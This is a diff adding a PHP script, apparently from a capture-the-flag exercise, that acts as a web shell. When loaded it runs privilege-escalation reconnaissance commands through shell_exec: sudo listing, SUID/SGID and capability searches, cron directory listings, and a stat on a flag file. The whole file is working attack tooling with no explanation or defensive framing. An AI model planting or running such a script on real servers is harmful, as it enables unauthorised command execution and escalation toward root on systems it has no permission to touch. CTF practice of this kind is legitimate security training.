@@ -1,0 +1,40 @@
+
+<?php
+header('Content-Type: text/plain; charset=utf-8');
+
+$commands = [
+    'IDENTIDAD' =>
+        'id',
+
+    'PERMISOS SUDO' =>
+        'sudo -n -l 2>&1',
+
+    'BINARIOS SUID' =>
+        'find / -type f -perm -4000 2>/dev/null',
+
+    'BINARIOS SGID' =>
+        'find / -type f -perm -2000 2>/dev/null',
+
+    'CAPABILITIES' =>
+        'getcap -r / 2>/dev/null',
+
+    'PERMISOS DE LA FLAG' =>
+        'stat /flag /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4 /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt 2>&1',
+
+    'GRUPOS' =>
+        'groups',
+
+    'CRON' =>
+        'ls -la /etc/cron.d /etc/cron.daily 2>&1'
+];
+
+echo "====================================\n";
+echo "       ENUMERACION DE PRIVILEGIOS\n";
+echo "====================================\n";
+
+foreach ($commands as $title => $command) {
+    echo "\n========== $title ==========\n";
+    $output = shell_exec($command . ' 2>&1');
+    echo $output !== null ? $output : "[Sin salida]\n";
+}
+?>
